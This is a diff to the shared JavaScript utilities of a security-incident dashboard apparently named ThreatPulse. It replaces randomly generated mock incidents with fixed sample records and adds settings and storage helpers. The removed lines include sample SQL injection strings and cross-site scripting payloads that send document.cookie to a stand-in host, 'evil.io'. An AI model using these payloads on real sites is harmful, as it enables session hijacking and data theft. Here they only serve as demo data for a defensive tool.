@@ -1,12 +1,5 @@
-/* ==========================================================================
-   ThreatPulse — shared client utilities
-   --------------------------------------------------------------------------
-   This file stands in for the REST layer that will talk to the Java
-   Servlet API (which in turn calls the Python Flask AI service). Every
-   function that should become a real fetch() call is marked with
-   TODO(API): <method> <path> — swap the mock body for the fetch and the
-   pages do not need to change.
-   ========================================================================== */
+// Shared functions for incidents, websites, settings and display.
+// API routes are noted beside the functions that need server integration.
 
 const API_BASE = '/api'; // Java servlet REST base path
 
@@ -50,112 +43,65 @@ const RECOMMENDED_ACTIONS = {
 };
 
 /* ---------------------------------------------------------------------- */
-/* Mock incident generation                                                */
+/* Sample incident records                                                */
 /* ---------------------------------------------------------------------- */
 
-function seededRandom(seed) {
-  let s = seed;
-  return function () {
-    s = (s * 9301 + 49297) % 233280;
-    return s / 233280;
-  };
-}
-
-function randomIp(rnd) {
-  return `${Math.floor(rnd() * 223) + 1}.${Math.floor(rnd() * 255)}.${Math.floor(rnd() * 255)}.${Math.floor(rnd() * 255)}`;
-}
-
-const GEOS = ['US-East', 'US-West', 'DE-Frankfurt', 'SG-Singapore', 'BR-SaoPaulo', 'RU-Moscow', 'NG-Lagos', 'IN-Mumbai', 'NL-Amsterdam', 'VN-Hanoi'];
-const USERS = ['j.alvarez', 'r.chen', 'k.osei', 'm.nowak', 'a.patel', 's.kowalski', 'svc-billing', 'admin', 'd.fontaine', 't.nguyen'];
-const ENDPOINTS = ['/login', '/api/v1/accounts', '/checkout', '/api/v1/search', '/admin/console', '/api/v1/export', '/reset-password'];
-const PAYLOAD_SAMPLES = [
-  "' OR '1'='1' --",
-  "<script>document.location='//evil.io/'+document.cookie</script>",
-  "'; DROP TABLE sessions; --",
-  "<img src=x onerror=fetch('//evil.io/c?'+document.cookie)>",
-  "admin'--",
-];
-
-function buildIncident(rnd, id) {
-  const types = Object.keys(THREAT_TYPES);
-  const type = types[Math.floor(rnd() * types.length)];
-  let severity, detail, ip = randomIp(rnd), geo = GEOS[Math.floor(rnd() * GEOS.length)];
-  const user = USERS[Math.floor(rnd() * USERS.length)];
-  const endpoint = ENDPOINTS[Math.floor(rnd() * ENDPOINTS.length)];
-  const score = +(rnd()).toFixed(2);
-
-  if (type === 'brute_force') {
-    const attempts = Math.floor(rnd() * 40) + 8;
-    severity = attempts > 25 ? 'critical' : 'high';
-    detail = `${attempts} failed login attempts in 3 min window`;
-  } else if (type === 'dos_flood') {
-    const rps = Math.floor(rnd() * 900) + 120;
-    severity = rps > 500 ? 'high' : 'medium';
-    detail = `${rps} req/s sustained for 90s, threshold 150 req/s`;
-  } else if (type === 'payload') {
-    severity = 'critical';
-    detail = PAYLOAD_SAMPLES[Math.floor(rnd() * PAYLOAD_SAMPLES.length)];
-  } else {
-    severity = score > 0.8 ? 'medium' : 'low';
-    detail = `Anomaly score ${score} — new IP/geo (${geo}) at unusual hour for ${user}`;
+// Test records for checking the incident screens.
+// Replace these records with the incident API when it is ready.
+function generateIncidents() {
+  const records = [
+    ['brute_force', 'high', 'open', '192.0.2.45', 'user01', '/login', '18 failed login attempts in 60 seconds', 0.9, 0],
+    ['dos_flood', 'high', 'acknowledged', '192.0.2.61', 'guest', '/search', 'Request rate exceeded the configured limit', 0.8, 1],
+    ['anomaly', 'medium', 'open', '192.0.2.72', 'user02', '/login', 'Login activity differs from the usual pattern', 0.72, 2],
+    ['payload', 'critical', 'open', '192.0.2.83', 'guest', '/search', 'Suspicious SQL input detected', 0.95, 3],
+    ['brute_force', 'high', 'resolved', '192.0.2.90', 'user03', '/login', 'Repeated failed login attempts', 0.85, 4],
+    ['anomaly', 'low', 'resolved', '192.0.2.34', 'user04', '/account', 'Unusual session activity', 0.45, 6],
+    ['payload', 'critical', 'acknowledged', '192.0.2.52', 'guest', '/search', 'Suspicious script input detected', 0.92, 8],
+    ['dos_flood', 'medium', 'resolved', '192.0.2.24', 'guest', '/products', 'Unusually high request volume', 0.65, 11]
+  ];
+  const incidents = [];
+  for (let i = 0; i < records.length; i++) {
+    const row = records[i];
+    incidents.push({
+      id: 'INC-' + (1001 + i),
+      websiteId: 'demo-portal',
+      type: row[0],
+      severity: row[1],
+      status: row[2],
+      ip: row[3],
+      user: row[4],
+      endpoint: row[5],
+      detail: row[6],
+      score: row[7],
+      timestamp: new Date(Date.now() - row[8] * 86400000).toISOString(),
+      geo: 'Unknown',
+      aiExplanation: row[6] + '.'
+    });
   }
-
-  const daysAgo = rnd() * 14;
-  const ts = new Date(Date.now() - daysAgo * 86400000 - rnd() * 3600000);
-  const statusRoll = rnd();
-  const status = statusRoll > 0.72 ? 'resolved' : statusRoll > 0.45 ? 'acknowledged' : 'open';
-
-  return {
-    id: `INC-${String(1000 + id)}`,
-    type, severity, status,
-    ip, geo, user, endpoint,
-    detail,
-    score,
-    timestamp: ts.toISOString(),
-    aiExplanation: buildExplanation(type, detail, user, ip),
-  };
-}
-
-function buildExplanation(type, detail, user, ip) {
-  switch (type) {
-    case 'brute_force':
-      return `The rule engine flagged repeated authentication failures from ${ip} against the same account within a short window, exceeding the configured threshold. This pattern is consistent with password guessing or credential stuffing rather than normal user error.`;
-    case 'dos_flood':
-      return `Request volume from ${ip} exceeded the per-source rate threshold across a sustained interval, with a request shape (timing, user agent, endpoint reuse) consistent with automated tooling rather than organic browsing.`;
-    case 'payload':
-      return `The signature engine matched known SQL injection / cross-site scripting patterns in the request payload. This is a direct exploitation attempt against the application layer, independent of request volume or login behavior.`;
-    case 'anomaly':
-      return `The Isolation Forest model scored this session as an outlier relative to ${user}'s historical baseline (login hour, source geography, and session volume). Isolation Forest isolates anomalies by measuring how few random partitions are needed to separate a point — outliers isolate faster, yielding a higher anomaly score. No signature or threshold rule fired; this is a behavioral deviation only.`;
-  }
-}
-
-function generateIncidents(count = 42, seed = 7) {
-  const rnd = seededRandom(seed);
-  const list = [];
-  for (let i = 0; i < count; i++) list.push(buildIncident(rnd, i));
-  return list.sort((a, b) => new Date(b.timestamp) - new Date(a.timestamp));
+  return incidents;
 }
 
 // TODO(API): GET /api/incidents?range=&severity=&type=&status=
 // Replace this cached mock with a fetch to the Java servlet, which proxies
 // to MySQL. Keep the same shape (array of incident objects above) so the
 // rendering code below does not change.
-const INCIDENTS_STORAGE_KEY = 'vantage_incidents';
+const INCIDENTS_STORAGE_KEY = 'threatpulse_incidents';
 
 function getIncidents() {
-  if (!window.__VANTAGE_INCIDENTS__) {
+  if (!window.__THREATPULSE_INCIDENTS__) {
     const cached = sessionStorage.getItem(INCIDENTS_STORAGE_KEY);
     if (cached) {
       try {
-        window.__VANTAGE_INCIDENTS__ = JSON.parse(cached);
+        window.__THREATPULSE_INCIDENTS__ = JSON.parse(cached);
       } catch (e) {
-        window.__VANTAGE_INCIDENTS__ = generateIncidents();
+        window.__THREATPULSE_INCIDENTS__ = generateIncidents();
       }
     } else {
-      window.__VANTAGE_INCIDENTS__ = generateIncidents();
+      window.__THREATPULSE_INCIDENTS__ = generateIncidents();
     }
   }
-  return window.__VANTAGE_INCIDENTS__;
+  sessionStorage.setItem(INCIDENTS_STORAGE_KEY, JSON.stringify(window.__THREATPULSE_INCIDENTS__));
+  return window.__THREATPULSE_INCIDENTS__;
 }
 
 // Call this after any create/update/delete so the change survives
@@ -190,7 +136,9 @@ function severityBadge(sev) {
 }
 
 function statusBadge(status) {
+  if (status === 'false_positive') return '<span class="badge badge-neutral">False positive</span>';
   if (status === 'resolved') return '<span class="badge badge-safe">Resolved</span>';
+  if (status === 'escalated') return '<span class="badge badge-high">Escalated</span>';
   if (status === 'acknowledged') return '<span class="badge badge-low">Acknowledged</span>';
   return '<span class="badge badge-neutral">Open</span>';
 }
@@ -211,4 +159,94 @@ function setActiveNav() {
 
 document.addEventListener('DOMContentLoaded', setActiveNav);
 
+/* ---------------------------------------------------------------------- */
+/* Notification preferences (Settings page)                                */
+/* ---------------------------------------------------------------------- */
+const NOTIF_STORAGE_KEY = 'threatpulse_notifications';
+const NOTIF_DEFAULTS = {
+  criticalEmail: true,
+  weeklySummary: true,
+  browserAlerts: false,
+};
 
+function getNotificationPrefs() {
+  try {
+    const stored = JSON.parse(localStorage.getItem(NOTIF_STORAGE_KEY));
+    return Object.assign({}, NOTIF_DEFAULTS, stored || {});
+  } catch (e) {
+    return Object.assign({}, NOTIF_DEFAULTS);
+  }
+}
+
+function saveNotificationPrefs(prefs) {
+  localStorage.setItem(NOTIF_STORAGE_KEY, JSON.stringify(prefs));
+}
+
+// Log values are text, not HTML.
+function escapeHtml(value) {
+  return String(value ?? '').replace(/[&<>"']/g, char => ({
+    '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'
+  })[char]);
+}
+
+document.addEventListener('DOMContentLoaded', () => {
+  document.querySelectorAll('.logout-link').forEach(link => {
+    link.addEventListener('click', () => sessionStorage.removeItem('threatpulse_analyst'));
+  });
+});
+
+// Browser preview records. Replace these functions with the Java API later.
+function readRecords(key, fallback) {
+  const value = sessionStorage.getItem(key);
+  if (value === null) return fallback;
+  try { return JSON.parse(value); } catch (error) { return fallback; }
+}
+function saveRecords(key, value) {
+  sessionStorage.setItem(key, JSON.stringify(value));
+}
+function getWebsites() {
+  return readRecords('tp_websites', [{ id: 'demo-portal', name: 'Demo Shopping Website', url: 'http://localhost:8080/shop' }]);
+}
+function saveWebsites(websites) {
+  // TODO(API): POST, PUT or DELETE /api/websites
+  saveRecords('tp_websites', websites);
+}
+function getBlocks() {
+  return readRecords('tp_blocks', []);
+}
+function saveBlocks(blocks) {
+  // TODO(API): POST, PUT or DELETE /api/blocks
+  saveRecords('tp_blocks', blocks);
+}
+function getPolicy() {
+  return readRecords('tp_policy', { attempts: 10, windowSeconds: 60, blockMinutes: 30, automatic: false });
+}
+function savePolicy(policy) {
+  // TODO(API): PUT /api/settings/policy
+  saveRecords('tp_policy', policy);
+}
+function newRecordId() {
+  return Date.now().toString(36) + '-' + Math.random().toString(36).slice(2, 9);
+}
+function websiteName(id) {
+  const website = getWebsites().find(item => item.id === id);
+  if (website) return website.name;
+  return id === 'demo-portal' ? 'Demo Shopping Website (removed)' : 'Unassigned website';
+}
+function activeIncident(incident) {
+  return incident.status !== 'resolved' && incident.status !== 'false_positive';
+}
+function validIPv4(ip) {
+  const parts = ip.split('.');
+  return parts.length === 4 && parts.every(part => /^(0|[1-9][0-9]{0,2})$/.test(part) && Number(part) <= 255);
+}
+function showMessage(id, message, error = false) {
+  const element = document.getElementById(id);
+  element.textContent = message;
+  element.classList.toggle('error', error);
+}
+function fillAnalyst() {
+  const name = localStorage.getItem('threatpulse_display_name') || sessionStorage.getItem('threatpulse_analyst') || 'Analyst';
+  document.getElementById('analystNameLabel').textContent = name;
+  document.getElementById('avatarInitial').textContent = name.charAt(0).toUpperCase();
+}
